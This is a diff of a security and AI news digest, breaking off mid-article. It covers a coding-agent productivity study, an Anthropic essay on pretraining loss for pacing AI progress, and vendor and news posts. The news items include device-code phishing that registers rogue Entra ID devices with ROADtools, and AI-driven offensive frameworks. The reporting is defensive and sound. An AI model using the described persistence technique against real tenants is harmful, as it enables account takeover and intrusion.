+Are coding agent users churning out more low-quality projects, as one journal’s study of AI-assisted writing suggests? In each survey, we asked participants to share a recent draft or working paper with us to assess whether coding agents affected the quality of research. An automated grader (Claude Opus 5.5) assessed both the quality of papers and the effort they would have taken without an LLM. For quality, we instructed the grader to rate papers on six dimensions and took their mean: the importance of the contribution, theoretical grounding, research design, data, the execution and robustness of the analysis, and the alignment of claims with evidence. For paper effort, we asked the grader to judge how much effort a competent team using pre-2023 tools would have needed to produce the paper, relative to published empirical papers in the same discipline. These are difficult concepts to measure, and our methods clearly can’t capture some dimensions of quality. But the measures strongly predict correlates of quality and effort.2 When we validated the measures, the quality score predicted journal placement, department status, and career stage. Quality was lowest for PhD students and peaked mid-career. The effort measure increased with the number of coauthors and research assistants, the number of tables and figures, and the existence of replication packages.
+
+At six months, early adopters’ papers scored higher than the control group’s on both quality and effort, after accounting for their baseline paper scores. Treated participants, in contrast, produced papers that scored no better or worse than the control group’s, suggesting that Claude Code access didn’t substantially raise the quality or effort of the research they pursued.
+
+One possible explanation for this result is that social science research isn’t constrained only by code but by other inputs into the process like developing ideas, designing research, and collecting data. To assess this, we asked participants which areas of research were a major constraint on producing more and better research—specifically, “How much does each of the following currently limit the quantity and quality of research you produce?” Figure 7 plots non-coding agent users’ responses to those questions against how much more the treated participants and early adopters used AI for each step in the research process.
+
+As Figure 4 showed, few researchers in the treated or control groups used AI to come up with ideas. But coming up with ideas wasn’t a commonly reported bottleneck. About a third of control participants called data cleaning and coding a moderate or major constraint, and both treated participants and early adopters used AI substantially more for that task. However, some of the most common bottlenecks were finding and accessing suitable data and actually writing the paper. For these tasks, treated participants looked quite similar to controls in their AI use, while early adopters reported substantially more AI use.
+
+These patterns suggest that access to coding agents to accelerate coding and analysis may be insufficient to improve social science output. But patterns of use among early adopters suggest that more thoroughly molding a research workflow around AI, like using coding agents to categorize a substantial corpus of qualitative text or consolidate new public data, could deliver stronger gains.
+
+Researchers’ views of the implications of AI
+
+How did exposure to coding agents change researchers’ views of AI? We asked a suite of questions about what researchers predicted for the future. We didn’t preregister most of these questions, so we treat the results as exploratory.
+
+Early adopters were more optimistic that AI would make social science better and make social scientists more productive (Figure 8). Treated participants were more optimistic than controls, on average, although the difference was small and marginally significant. Still, these patterns suggest that coding agent use is associated with greater positivity about AI’s future impact.
+
+We also asked whether participants expected AI to be as good as the best researchers by 2030 for a variety of tasks. Researchers overwhelmingly expected AI to match the best humans in data analysis (89%), data gathering (73%), and writing (70%). Fewer expected AI capabilities to match humans in the full research cycle (36%) or in deriving breakthrough findings (29%). Early adopters were more optimistic across the areas we asked about; there was very little difference between treated and control groups. Taken together, the findings suggest that random exposure to coding agents—and by extension, use of AI—didn’t change researchers’ expectations of AI’s capabilities.
+
+What other changes do researchers expect, for both collaborations in the field and the institutions through which they work? We predicted that exposure to coding agents would reduce researchers’ interest in collaborative research, but we found little difference between the control and treated groups on whether they said they were likely to coauthor their next research project.
+
+Finally, we asked researchers how they expected AI to reshape their field as a whole. Most respondents expected that by 2030, AI would be used extensively in review and publication. They also anticipated that an increase in the volume of published research would fracture scholarly communities. However, across these predictions, there were few differences by coding agent exposure.
+
+Small differences did emerge when we asked about employment, promotion, and training. Treated participants were somewhat less likely to expect labor-replacing institutional changes, such as layoffs of tenured faculty and dropping coding and statistics classes from doctoral programs. Perhaps experience with prompting coding agents showed researchers that human input remained valuable for research output.
+
+Together, these results provide mixed evidence on how exposure to coding agents affects how researchers view AI and think about the future. Researchers with ambitious expectations about the trajectory of AI capabilities selected into early adoption of coding agents. But exposure to coding agents, at least in this sample, did little to change researchers’ views relative to controls.
+
+Discussion
+
+This study evaluates the effect of coding agents on social scientists’ research productivity. Early adoption of coding agents was associated with increased research output, and this research scored higher on an LLM-based quality measure. Randomly assigning access to coding agents increased AI use and the number of projects started, but it didn’t increase the number of papers posted or submitted to journals over the course of six months, and it had no detectable impact on research quality compared with controls. Treated participants primarily increased AI use to do coding and robustness checks, without pointing it toward other bottlenecks such as finding and accessing data.
+
+Our findings suggest both challenges and potential for AI tools in accelerating science. To our knowledge, this is the first randomized controlled trial of sustained AI coding agent access on scientific output, so it could be informative for future work in other disciplines as well. The treatment amounted to a relatively small subscription fee ($200 for the two months) that changed researchers’ AI use and allowed them to initiate more research. But realizing the full potential of these tools likely requires substantial changes in scientific workflow, rather than automating individual coding tasks.
+
+This study also provides a rare evaluation of the impact of AI coding agents on productivity in knowledge work other than software engineering. It showed that researchers randomly receiving AI access mainly used it to accelerate coding and analysis, but didn’t otherwise substantially change how they worked. In contrast, early adopters of coding agents applied AI across a wider range of tasks. The workflows of these early adopters suggest that for coding agents to accelerate work other than software engineering, they may require broad and creative application to noncoding tasks.
+
+References
+
+Brodeur, Abel, David Valenta, Alexandru Marcoci, et al. 2026. “AI-Assisted Teams Outperform AI-Led Teams but Not Human-Only Teams in Assessing Research Reproducibility in Quantitative Social Science.” PNAS 123 (22): e2524747123. https://doi.org/10.1073/pnas.2524747123
+
+Gartenberg, Claudine, Sharique Hasan, Alex Murray, and Lamar Pierce. 2026. “More Versus Better: Artificial Intelligence, Incentives, and the Emerging Crisis in Peer Review.” Organization Science 37 (3). https://doi.org/10.1287/orsc.2026.ed.v37.n3
+
+Hermle, Johannes, Benjamin Jones, Lukas Althoff, Ryan Heller, Thomas Lyttelton, Carolyn Stein, Nathan Wilmers, Maxim Massenkoff, and Peter McCrory. 2026. “AI for Scientific Discovery: How Researchers Use Claude.” Anthropic. https://www.anthropic.com/research/how-researchers-use-claude
+
+Lyttelton, Thomas, Maxim Massenkoff, and Nathan Wilmers. 2026. “Coding Agents in the Social Sciences.” Anthropic. https://www.anthropic.com/research/coding-agents-social-sciences
+
+Nature Index. 2025. “2025 Research Leaders: Leading Institutions.” Nature. https://www.nature.com/nature-index/research-leaders/2025/institution/all/all/global
+
+Wang, Binglu, Weixin Liang, Jiahui Xue, Yuhui Zhang, Hancheng Cao, Dashun Wang, and Yian Yin. 2026. “Human-AI Collaboration in Science at Scale: A Global Large-Scale Randomized Field Experiment.” arXiv:2605.24180. https://arxiv.org/abs/2605.24180
 
 ### [Who owns the AI already running in your organization?](https://webflow.sysdig.com/blog/who-owns-the-ai-already-running-in-your-organization)
 2026-12-07 · Falco / Sysdig Blog · Falco / Sysdig
@@ -18757,271 +19573,151 @@ Evidence: press · single source · full text
 
 More than 300 organizations had some unwelcome additions to their Microsoft 365 environments in November: devices registered by phishers intent on sticking around. Researchers at Huntress said on Thursday they'd spotted 468 instances of miscreants registering their own devices in victims' Microsoft Entra ID environments, giving themselves persistent access to corporate cloud services. The researchers traced the activity to 326 compromised user accounts across 305 organizations in November alone, and say the campaign is ongoing. The attackers are exploiting Microsoft's device code authentication mechanism, which lets users sign in on devices that lack a suitable interface for entering credentials. Victims are tricked into authorizing a login on Microsoft's legitimate authentication page, handing hackers session tokens without needing to steal passwords. One lure was a bogus non-disclosure agreement supposedly protected by Adobe, which victims were told they needed to authenticate with Microsoft to access. Rather than simply hijack an account, the crooks appear to be using the publicly available ROADtools toolkit to register their own Windows devices in victims' Entra ID tenants. That means they can keep access even if the victim changes their password. That's thanks to Microsoft's Primary Refresh Token (PRT), which facilitates single sign-on across applications. In the attacks observed by Huntress, the crooks used their newfound access to get into Microsoft Office and, in some cases, OneDrive, SharePoint, and Exchange. "Microsoft invalidates a PRT on a password change only when the token was obtained with the password, and here it comes from a phished token instead," the researchers explained. The attackers have left some fairly conspicuous clues for sysadmins. Their purported Windows machines report a build number associated with a version of Windows 10 that Microsoft stopped servicing in 2021. It's also the default build number used by ROADtools. Most rogue device names also began with MH- followed by 16 uppercase hexadecimal characters. The crooks appear to keep office hours, with Huntress recording little activity over weekends. Most initial suspicious sign-ins came from US and UK home and business broadband connections, though that tells us little about the attackers' actual location. The crooks are making liberal use of residential proxies too, but huntress didn't see any residential proxy IP used against more than two victims, limiting the usefulness of IP blocklists. Huntress hasn't attributed the campaign to a known threat group, although the researchers noted similarities to a device code phishing operation documented by Microsoft in February 2025 and attributed to a crew it tracks as Storm-2372. The Register asked Microsoft whether it's aware of the latest campaign and whether it plans to change its authentication mechanisms to prevent this type of abuse, but hasn't received a response. The availability of the tools used in these attacks makes attribution difficult. Huntress is tracking two additional clusters of suspicious device registrations, though it's unclear whether the same miscreants are responsible. The security firm is urging admins to scrutinize Entra audit logs for suspicious device registrations, review authentication methods and mailbox rules on compromised accounts, and restrict who can enroll new devices. Those paying for Microsoft's Conditional Access capabilities can block device code authentication altogether. For those who've already fallen victim, add another item to the incident response checklist: alongside revoking sessions and resetting credentials, admins need to delete the offending device from Entra ID. ®
 
-### [Sovereignty You Control, at the Level You Need](https://feeds.fortinet.com/~/975958745/0/fortinet/blogs~Sovereignty-You-Control-at-the-Level-You-Need)
-2026-12-04 · Fortinet Blog · Fortinet
-Evidence: first-party · single source · full text
-
-> Since September 11, 2026, the Cyber Resilience Act has required manufacturers to report actively exploited vulnerabilities and severe security incidents involving products with...
-
-For years, security sovereignty meant choosing an appropriate data center region. Today, that’s no longer enough. Organizations must also consider who can access their security systems, how those systems are operated, and what happens if a provider’s cloud, updates, or support become unavailable. AI raises another question: Could prompts and proprietary data end up somewhere the organization never intended?
-
-Sovereignty is a spectrum, and every organization sits at a different point along it. A retailer may require data residency, while a ministry or agency may need a system that operates with no external connection. The right approach is to give organizations control over sovereignty at the level they need.
-
-Why Sovereignty Matters Now
-
-Five forces have moved sovereignty from a compliance consideration to a strategic priority:
-
-Geopolitics: Trade disputes, sanctions, and export controls can disrupt access to technology and support. Organizations need to understand whether their security would keep running if a government restriction or supply chain dispute interrupted a provider’s services.
-
-Regulation: Existing rules already address supplier accountability and operational resilience. NIS2 includes supply chain security requirements, and the Digital Operational Resilience Act (DORA) sets requirements for managing third-party information and communications technology (ICT) risk in financial services. Since September 11, 2026, the Cyber Resilience Act has required manufacturers to report actively exploited vulnerabilities and severe security incidents involving products with digital elements. France’s SecNumCloud qualification sets requirements to protect against non-European laws and interference. Looking ahead, the proposed EU Cloud and AI Development Act (CADA) defines four levels of sovereignty assurance for public-sector cloud and AI services, based on risk assessments. Together, these frameworks define sovereignty through jurisdiction, ownership, operational control, and location.
-
-Procurement: Sovereignty requirements are increasingly appearing in tenders. Buyers are asking for in-country operations, local control of keys and logs, and a credible exit plan. Suppliers need to show how their architectures and operating models meet these requirements.
-
-Global requirements: Sovereignty concerns extend beyond Europe. For example, India’s CERT-In directions require covered organizations to securely retain ICT system logs within India for a rolling period of 180 days. Organizations operating internationally must account for each jurisdiction's requirements, sector, and data type.
-
-AI: AI adoption introduces additional questions about data handling. Depending on a service’s terms and configuration, information submitted to an external model may be retained or used for further training. Organizations need to understand these conditions and control how prompts, proprietary data, and related telemetry are processed, stored, and accessed.
-
-How Fortinet Helps: Three Pillars on One Foundation
-
-Fortinet Sovereign Solutions help organizations determine the level of sovereignty each part of their environment requires and adjust as those requirements evolve. This approach is built on three pillars:
-
-Deployment choice: Run security where it’s needed. Deploy on-premises, in a private or sovereign cloud, or through a trusted local operator. For environments that require strict isolation, supported products can also run in air-gapped configurations. A shared security foundation lets organizations adapt their deployment model while keeping policies and operations consistent.
-
-Data control: Keep data within defined boundaries. Inspect and decrypt traffic inside the organization’s environment. Retain logs, telemetry, and audit evidence on infrastructure it controls, with policies governing encryption keys, access, and retention.
-
-Operational control and assurance: Maintain control and demonstrate it. Define who can administer, update, or access security systems, and from where. Design essential security functions to continue operating if external connectivity is lost. Keep the records needed to demonstrate these controls to auditors and regulators.
-
-The Single Foundation Behind the Three Pillars
-
-These three pillars rely on a unified security architecture that gives organizations control over enforcement, management, and threat intelligence. Fortinet brings these capabilities together, enabling teams to apply consistent policies, operate security systems in their own environments, and sustain protection as sovereignty requirements evolve.
-
-A common operating system for enforcement: FortiOS provides a unified foundation across FortiGate firewalls, secure SD-WAN, and Fortinet SASE offerings, helping organizations maintain consistent security policies across environments.
-
-Customer-hosted management and security operations: FortiManager, FortiAnalyzer, FortiSIEM, and FortiSOAR can be deployed within an organization’s own environment, giving teams local control over management, security analytics, and response workflows.
-
-Threat intelligence delivered locally: FortiManager can serve as a local FortiGuard Distribution Server, distributing supported security updates to managed devices. In air-gapped environments, update packages, licensing information, and related files are transferred through a controlled manual process. This allows organizations to apply global threat intelligence across closed networks while controlling how updates enter the environment.
-
-What Sets Fortinet Apart
-
-Evaluating sovereignty requires looking beyond where a service stores data. Organizations also need to assess where its enforcement and management functions run, who administers them, and which external services it relies on. Fortinet supports these decisions across several areas:
-
-Customer-hosted security: Fortinet offers deployment options that keep enforcement, management, analytics, and response on infrastructure the organization controls. This extends local control beyond data storage to the systems that run security.
-
-Support for isolated environments: Supported configurations of FortiGate, FortiManager, FortiAnalyzer, FortiSIEM, FortiSOAR, FortiSandbox, FortiEDR, on-premises FortiNDR, and FortiSASE Sovereign can run in isolated networks. Planning should account for each product’s licensing, update process, integrations, and features that rely on external connectivity.
-
-Locally operated security analytics and response: FortiSIEM and FortiSOAR can run in an organization’s own data center, allowing security teams to control where they analyze events and execute response workflows. Air-gapped deployments rely on supported local components and offline processes designed for that environment.
-
-AI security with local inspection: FortiAIGate is a self-hosted AI security and governance gateway that inspects AI interactions locally on infrastructure the organization controls. It helps enforce policies governing prompts, responses, and sensitive data. The organization’s model and hosting environment determine where approved AI requests are processed.
-
-An integrated security platform: A shared FortiOS foundation and integration across the Fortinet AI-Native Security Fabric connect enforcement, management, and security operations. This helps organizations maintain a consistent approach as sovereignty requirements differ across branches, data centers, and remote access environments. FortiSASE Sovereign extends this approach to private SASE deployments, providing local control over infrastructure, policies, and data.
-
-Support for local provider models: When requirements call for an EU-controlled or locally operated provider, organizations must assess the full service arrangement, including ownership, jurisdiction, administration, and supply chain dependencies. Fortinet technologies can support the security architecture within this model, but qualification depends on the applicable framework and the service as a whole.
-
-Four Ways Organizations Use It
-
-Sovereignty requirements become concrete when applied to the systems, data, and operations an organization needs to protect. Whether the priority is keeping essential services running, controlling access to sensitive information, or governing AI use, the security architecture must support those needs. The following examples illustrate how the three pillars apply in different environments:
-
-Critical infrastructure and operational technology: Energy, water, and transportation operators need protection that remains operational when external connections are unavailable. FortiGate, FortiManager, and FortiAnalyzer support isolated deployments, with FortiGuard updates delivered locally through controlled processes. This helps operators maintain protection and visibility while reducing reliance on external dependencies.
-
-Government and defense: Agencies need control over who operates their security systems and where sensitive information and audit evidence are stored. Customer-hosted FortiGate, FortiManager, FortiSIEM, and FortiSOAR can support in-country or air-gapped architectures, with administration and access controls tailored to agency requirements.
-
-Regulated financial services: Banks and insurers must show how they manage ICT supplier risk, maintain operational resilience, and prepare for service transitions. Customer-hosted management and security operations allow them to retain control of security records and workflows. These capabilities provide a technical foundation for continuity and exit planning, complemented by the necessary contractual and operational arrangements.
-
-Sovereign AI: Organizations building AI on private or in-country infrastructure need to protect their models, prompts, and data. FortiAIGate inspects AI interactions locally and enforces policies, while FortiGate and FortiAnalyzer provide network protection and security visibility. Together with appropriately hosted models and controlled integrations, these capabilities help keep sensitive AI workflows within defined boundaries.
-
-Start with the Level You Need
-
-Sovereignty comes down to choices about where security operates, who controls it, and how that control is demonstrated. These choices evolve as regulations, business needs, and geopolitical conditions change. Fortinet combines flexible deployment, local data control, and integrated security operations to help organizations meet today’s requirements and adapt over time.
-
-Start by identifying which systems require data residency, local operational control, or complete isolation. You can then work with Fortinet experts to align your security architecture with each environment’s sovereignty requirements.
-
-### [Project Gutenberg stuck offline after vandal turns book pages into smut link farm](https://www.theregister.com/security/2026/12/04/project-gutenberg-stuck-offline-after-vandal-turns-book-pages-into-smut-link-farm/5314326)
-2026-12-04 · The Register Security
-Evidence: press · single source · full text
-
-> Eric Hellman, executive director of the Project Gutenberg Literary Archive Foundation, told The Register that the incident occurred on November 15 and was discovered by a...
-
-Project Gutenberg has been offline for more than two weeks after an intruder used credentials belonging to its late CEO to pepper popular book pages with links to porn sites. Founded in 1971, Project Gutenberg is the oldest digital library and offers tens of thousands of free ebooks, the vast majority of which are works whose US copyrights have expired. Its collection is available without registration or payment. Eric Hellman, executive director of the Project Gutenberg Literary Archive Foundation, told The Register that the incident occurred on November 15 and was discovered by a staffer a few hours later. Hellman confirmed that internal systems had been compromised but reported no data theft, deletion, or encryption. It's not yet clear how the miscreant got hold of the credentials or how many book pages they managed to deface. Perhaps the most frustrating chapter in this particular tale is that Project Gutenberg says it could have been back online a fortnight ago. Hellman told us the website was ready to return three days after the incident, but the Information Security Office at the University of North Carolina, which hosts the website, has yet to sign off on its return. "The website has not been turned on because the Information Security Office at the University of North Carolina, a unit of which hosts our website, has apparently not had time to review our security checklist," Hellman told The Register. "I'm sure they have bigger fish to fry." We've asked the university what's taking so long and will update this story if we hear back. In an update posted to Facebook over the weekend, Project Gutenberg assured readers that its books would be available to search, read, and download as usual once its web servers were back online. Some of the project's internal tools, including those used to administer its catalog, upload new books, and handle copyright clearance, will take a little longer to return. Its internal book-building tool is already back in action. As for who was responsible, Hellman offered a two-word assessment: "Claude kiddies." In the meantime, anyone hoping to get stuck into a bit of Dickens will have to wait for the university's security team to finish its reading. ®
+### [Top NCC Group (NCC) Competitors 2026](https://news.google.com/rss/articles/CBMie0FVX3lxTE5LU0hSek5BY2xpZnlDWjRld2dRZkVPUU96NnhvRWt3cEhNZEg2Ny1MckR4Z3FXSDk4NFphU3NEWWdZbUpFTlV1bzdmTGFXNy1xei1QZnM2YjN6dnNaRUd6OWdYNHNrUE1DcnNMeV9QTHdFeVpFRi1FaUlIRQ?oc=5)
+2026-12-04 · Google News: NCC Group · NCC Group
+Evidence: aggregator · aggregator only · no text
 
 ### [Booz Allen CEO Horacio Rozanski: AI and quantum raise cyber risk](https://news.google.com/rss/articles/CBMiqgFBVV95cUxOUVI5MHRGX1gzc1hLLUFtdVA2Si1vdk5DaHB6MEpBc2Y3VGhuNGIwUTFhZzNFYVplT2Ita2h3TnJHTTJBZ1otVTFZSFEtUmZGb0lZNGtwdVB3c01nNVBSZ0hSOEtkWGZmWEJ0cEQzUHdjVEplMFdOU2xneXozcWpMNlBIZUVJam4xZ2hnb0pxSDdfcnY1MmUwemkwNE5KZzFrTUIzWWZoaVYtdw?oc=5)
 2026-12-04 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
-### [Top NCC Group (NCC) Competitors 2026](https://news.google.com/rss/articles/CBMie0FVX3lxTE5LU0hSek5BY2xpZnlDWjRld2dRZkVPUU96NnhvRWt3cEhNZEg2Ny1MckR4Z3FXSDk4NFphU3NEWWdZbUpFTlV1bzdmTGFXNy1xei1QZnM2YjN6dnNaRUd6OWdYNHNrUE1DcnNMeV9QTHdFeVpFRi1FaUlIRQ?oc=5)
-2026-12-04 · Google News: NCC Group · NCC Group
+### [Brian Hermann: DISA Pursues Production OTA to Offer Thunderdome to Allies](https://news.google.com/rss/articles/CBMimgFBVV95cUxQVXkzVEt0eUVQc2lmRDdTLW9WT05neDJTQWJiYmVIbWx5NmFGbHhqQ3o1eDhOX2lvWUNjZEc4Y0FXSFZ1X2wtTm1jY2trLTVUMk1kWHBwOHhiT1lJQUZndzJsTEpicVhfMVFVSlBES0xVVTdBb0R6RUduWFZlZEtQVkNpUGNHWDlaNzRDeWRmX3daS2dXOTM0MVp3?oc=5)
+2026-12-04 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
-### [Three Rules for Stopping ARTEX and Other Agentic Offensive Frameworks by Snehal Patel](https://www.vectra.ai/blog/three-rules-for-stopping-artex-and-other-agentic-offensive-frameworks)
-2026-12-04 · Vectra AI Blog · Vectra AI
+### [Measuring model capabilities for pacing the frontier](https://www.anthropic.com/research/measuring-capabilities-pacing-frontier)
+2026-12-04 · Anthropic Research
 Evidence: first-party · single source · full text
 
-> Attacks will get quieter as AOFs mature, so their first steps will look like weak signals
+> By Jared Kaplan, Co-founder and Chief Science Officer, Anthropic
 
-Indicators expire. Behavior doesn't. Here's how to stop the next one at machine speed.
+By Jared Kaplan, Co-founder and Chief Science Officer, Anthropic.
 
-The FBI warned about ARTEX in November, and the security industry did what it always does: it published lists of user agents, folder names, domains and callback infrastructure.
+Last month Jakub Pachocki, OpenAI’s Chief Scientist, published OpenAI’s pretraining loss trend over time, going back to GPT-3.5. He proposed that labs could individually use this measure to help pace the frontier: they could each adopt “common limits” based on loss and other measurements, and commit not to cross each limit until their ability to understand and monitor AI behavior has reached a particular milestone.
 
-Those lists started going stale the day they were published. ARTEX forks rename their strings, rotate infrastructure and swap libraries, often weekly, and one is the same code under a new name. A list of known strings is yesterday's news.
+Labs rarely share this kind of data, and Jakub’s article is a valuable contribution. I’m eager to collaborate on shared measures for pacing, and I’m responding in kind by sharing Anthropic’s pretraining loss curve below.
 
-What doesn't go stale is what an attacker has to do once inside. Call home. Map the environment. Take credentials. Move. Act. That's true whether a person runs the attack or an agentic offensive framework (AOF) does, and it's where you win.
+Given our uncertainties about alignment, we must avoid recursive self-improvement without human oversight. In this article, I’ll expand on the advantages and disadvantages of loss as a metric for helping us avoid it.
 
-Three rules for the AOF era
+Pretraining loss (often expressed as “perplexity”) measures the ability of raw pretrained LLMs to compress information in text. Importantly, it does not depend on the second stage of training, reinforcement learning (RL). The RL stage teaches models how to, among other things, solve science problems, write code, and be helpful, honest, and harmless AI assistants.
 
-AOFs such as ARTEX hand an intrusion to AI agents that plan it, run real attack tools and keep going until they reach a goal. The techniques aren't new. The scale and speed are.
+Loss is an excellent research tool—for example, it can be used to forecast the strength of a model after its pretraining. But as the basis for a limit it has three drawbacks, which a complete pacing regime would need to mitigate:
 
-Rule 1: Assume they'll get in. The math says so.
+Loss misses a lot about what makes models capable. The arrival of large-scale RL brought large gains in capability, as measured on metrics like the Epoch Capabilities Index (ECI), but almost no change in loss.
 
-When an attack costs almost nothing to run, attackers run it everywhere. CrowdStrike watched one operator go after more than 200 organizations in 14 countries in 11 days (CrowdStrike). Most attempts fail. Some don't, and some of those reach privileged access in under three hours (FBI). Prevention still matters; just plan for the attacker who's already signed in.
+It is easy to game or Goodhart. It is possible for a lab to make its loss look worse without making a resulting model any weaker. Measures like the ECI can be gamed too, but at greater cost. I expand on the difference below.
 
-Rule 2: Shrink what they can find, all the time.
+Limiting pretraining loss would incentivize labs to do more RL. If only pretraining is limited, labs will scale up RL instead. That may be a more dangerous path.
 
-AOFs make discovery free. Microsoft watched an agent go from a leaked secret to Key Vault exfiltration in about five minutes (Microsoft). When exposure is found in minutes, a quarterly review can't keep up. Exposed secrets, forgotten OAuth apps, excessive permissions and risky access paths need continuous attention.
+Note that loss is still a far better metric for model capabilities than total training compute. This is because algorithmic progress has been swift, and has dominated the growth in model capabilities over the last few years. As Sam McCandlish noted earlier, training compute for our models has typically been over-estimated in public discussions. To provide one datapoint, most of the Claude models Anthropic released this year, including ones that have pushed the frontier of capabilities, were trained with less compute than 1e26 FLOPs (the number of calculations in a training run). In many cases they used considerably less. Increases in AI R&D productivity mean it might even be possible for a model developer with no limitations on their rate of internal progress to remain on the frontier without training models with more than 1e26 FLOPs. (To be clear, compute remains perhaps the most important resource for AI research and development.)
 
-Rule 3: You can't automate on noise.
+Below I share Anthropic’s loss curve and discuss the advantages of using loss as part of a pacing regime. Then, I discuss the three drawbacks listed above in more detail. I end with our overall recommendations for pacing AI progress.
 
-Three forces are hitting the SOC at once. Attacks will get quieter as AOFs mature, so their first steps will look like weak signals. Detections will multiply as cheap attacks arrive in volume. And the time to respond keeps shrinking. The traditional process of alert, queue, analyst and ticket can't scale to that, and neither can automation built on weak signals.
+Loss and ECI trends over time
 
-You need agents that investigate the weak signals humans never reach and, with the right context, turn them into a few high-fidelity ones. That's the signal you can safely automate on.
+Figure 1 shows Anthropic’s pretraining loss versus OpenAI’s. Each lab measures loss on its own codebase, so the scales cannot be compared, but the patterns can.
 
-What it takes to stop one
+Figure 1. Pretraining loss over time. The datasets and units differ, so heights are not comparable between OpenAI and Anthropic. The lowest-loss internal Anthropic model on this plot is our most capable internally deployed model. Note that we measured the losses for Claude 1, Claude 3 Opus, and Claude 3.7 Sonnet on a near-final checkpoint (not the one released). Claude models are dated at internal release, except for Claude 1 and Claude 2, which are dated at public release. Fable 5.1 is dated at an earlier internal version of that model.
 
-1. Watch what attackers do, not what they're called
+Compare this to a measure of total model capability, like the Epoch Capability Index (ECI) or Anthropic’s internal version of the same (AECI), which combines many different capability benchmarks into one scale. The AECI captures progress from pretraining, RL, and whatever else may be invented next. This kind of measure has issues too—in particular, many of the key benchmarks it includes are becoming saturated (that is, they’re too easy for today’s models). But with more effort, it may be feasible to create an appropriate aggregate capability metric.
 
-Vectra AI's detections are built on behavior: AI models that recognize tunnels, reconnaissance, credential abuse, lateral movement and privilege changes, whatever tool performs them. A new fork doesn't need a new detection. Indicators such as JA4 fingerprints, user agents and domains add context, pointing to the likely tool and powering some hunts, and Vectra AI ships detections for the best-known frameworks. But a strategy that depends on such indicators only catches attacks someone has already seen.
+The two labs’ pretraining loss curves have rather different shapes, but as can be seen below, the labs’ best released models have stayed within about ten points of each other on the AECI. That is an early sign that loss alone does not determine capability. Claude 3.5, 3.6, and 3.7 Sonnet follow the same pattern: they have near-identical pretraining losses, but their AECI scores differ (130, 133, and 140, respectively).
 
-2. Stop looking through keyholes
+Figure 2. Anthropic ECI (Anthropic’s internal version of the Epoch Capabilities Index) values over time for Anthropic and OpenAI. Note that Claude models are tested at their best internal settings whereas the data from OpenAI’s models are from public settings, so the two lines are not like-for-like. Claude models are dated at internal release, except Claude 2, which is at public release. The point for Fable 5.1 is from an earlier internal version of that model. Note that we do not have ECI data for the unreleased OpenAI model shown in Figure 1.
 
-An AOF doesn't care where one security tool ends and the next begins. Vectra AI watches the network, Active Directory, Entra ID and Microsoft 365, and the cloud across Azure, AWS, GCP and OCI, and ties every detection to the account or host behind it. You see one attack instead of a dozen alerts in a dozen queues, along with the risky access paths and excessive permissions AOFs hunt for.
+Advantages of loss as a pacing measure
 
-3. Put agentic investigation where the signal is
+Jakub’s case for using loss as a pacing measure is based on the following three points. First, a wide range of capabilities can be broadly described by this one number. Second, loss has stayed informative for years, whereas benchmarks saturate over time and have to be replaced. Loss may remain meaningful even as models become superhuman on benchmarks, and thus become harder to test. And third, because new capabilities have emerged as loss has fallen, loss might warn of capabilities that nobody is explicitly testing for yet.
 
-Many approaches put the AI downstream: the platform hands alerts to a separate AI tool. But the detection layer still sets its thresholds for a human queue, so the weak early signals of an attack are dropped before any investigation sees them.
+Another argument in favor of loss concerns timing. We might like to know how strong a model is before RL begins, in case it is strong enough that RL itself is risky. Loss can be measured at that point, and I think this is a great way for labs to forecast the likely capabilities of future models. However, safe direct measurement of capabilities, which can be done early via a small amount of RL or supervised finetuning, should (in addition to pretraining loss) also help set speed limits for pacing.
 
-Vectra AI builds agentic investigation into the platform, next to the detections and the data behind them. Its agents work through many detections at once, add context such as role, privilege and normal behavior, run their own queries and return a verdict with a confidence level. Because every signal is judged in context, the platform can operate on far more weak signals than a human team could review. Sensitivity goes up, and false positives go down. High-confidence verdicts can trigger pre-approved containment; lower-confidence ones come with the checks needed to decide.
+Disadvantages of loss as a pacing measure
 
-What this looks like in real life
+Jakub acknowledges several difficulties in his article. For one, loss is less objective than it looks. It depends on the choice of dataset (much as ECI depends on the choice of benchmarks); a model trained on more code will score better on a codebase. And for another, because nobody knows the lowest achievable loss, it is hard to say how much a given improvement matters.
 
-Case 1: Caught early, judged right
+I’ll now expand on the three disadvantages of loss that I outlined above. Mitigating these drawbacks will be an important part of arriving at shared measures for pacing the frontier.
 
-A commercial autonomous pentest platform, an AOF used legitimately, ran against an environment for three and a half hours. Vectra AI raised 15 detections and tied them to one host, the first more than two hours before the tool reached the domain controllers. Agentic Investigations identified the testing tool from DNS names and probe artifacts and returned "leaning benign, moderate confidence: verify before escalating." The agents knew not to shut down an authorized test.
+Disadvantage 1: Loss only includes pretraining progress
 
-Case 2: A stolen key, used at machine speed
+Loss does not account for advances outside pretraining. The most important of these is RL, now a crucial part of model training that can greatly increase what a model can do without changing its pretraining loss.
 
-An attacker used a stolen cloud workload credential the way an AOF does: fast, wide and relentless. No tool signature gave it away. The behavior did.
+On OpenAI’s loss plot (reproduced in Figure 1, above), GPT-4o and o1 were presented as a single point, with a loss of about 0.904. o3’s loss was just slightly lower, at 0.902. Yet the score on the AECI for these models rose from 127 for GPT-4o, to 142.5 for o1, and 149 for o3. Or consider the numbers for GPT-4.5: its loss (about 0.876) was lower than o3’s (0.902), but its AECI score was only 137 (again, compared to 149 for o3).
 
-Your to-do list for Monday
+So the arrival of large-scale RL, arguably the most important change in AI research in the last few years, is invisible if one just looks at loss. A policy limit based on loss would have blocked GPT-4.5 before it blocked o3, despite the latter being more capable according to the AECI. Similar patterns can be seen in our data (as with the three Sonnet models mentioned above; in Figure 3, these cases appear as vertical lines between the dots).
 
-Find exposed secrets before they do. Scan code and public apps, rotate what you find, and remove dormant OAuth apps and integrations. Gut check: which non-human identities could we revoke today?
+Figure 3. Anthropic ECI versus pretraining loss. Each lab’s loss is measured on its own codebase, so horizontal positions do not compare across panels. As in Figure 2, AECI values are Anthropic’s internal version of ECI.
 
-Take the easy targets off the internet: admin interfaces, public API specs and unpatched edge appliances.
+Loss is clearly informative. For models released this year, the charts show that AECI rises as loss falls. The relationship between the two variables has not, however, been stable over time. METR estimates that OpenAI’s loss has been falling “roughly 4 to 10 times” faster since early 2026, without a comparable acceleration in ECI.
 
-Check that the logs you're assuming are on, especially Entra sign-in, audit, service-principal and Graph activity logs.
+Disadvantage 2: Loss can be gamed or Goodharted
 
-Make sure you can follow one attack from sign-in, through the network and into the cloud, in one view.
